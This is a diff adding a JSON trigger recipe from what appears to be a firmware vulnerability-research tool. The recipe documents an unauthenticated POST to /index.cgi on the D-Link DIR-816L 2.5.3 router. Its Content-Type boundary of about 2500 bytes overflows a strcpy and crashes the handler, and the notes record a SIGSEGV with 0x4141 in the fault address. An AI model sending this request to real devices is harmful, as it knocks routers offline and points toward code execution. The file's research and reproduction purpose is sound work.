@@ -1,0 +1,25 @@
+{
+  "schema": "mango.dynamic-trigger-recipes/1",
+  "target": "D-Link DIR-816L 2.5.3",
+  "provenance": "docs/2026-12-23-DIR816L-multipart-CONTENT-TYPE动态崩溃.md; docs/2026-12-23-DIR816L-index.cgi静态发现.md",
+  "recipes": [
+    {
+      "id": "dlink-dir816l-253-indexcgi-contenttype-boundary",
+      "cves": [],
+      "match": {"handler": "_read_multipart_form_data", "source_param": "CONTENT_TYPE", "sink": "strcpy"},
+      "transport": "http",
+      "request": {
+        "method": "POST",
+        "target": "/index.cgi",
+        "headers": {"Content-Type": "multipart/form-data; boundary=<2500x A>"},
+        "body": ""
+      },
+      "evidence": {"type": "child_sigsegv"},
+      "preconditions": [
+        "boundary length >= ~2070 开始 200/0 空 body；2500 有 strace SIGSEGV（si_addr 低两位 0x4141），3 次重复。",
+        "无认证；n=16 正常登录页是 control，n=2500 后再次 n=16 仍正常。",
+        "还未做 BOF offset 精确二分，不是最终 reproducible min offset。"
+      ]
+    }
+  ]
+}
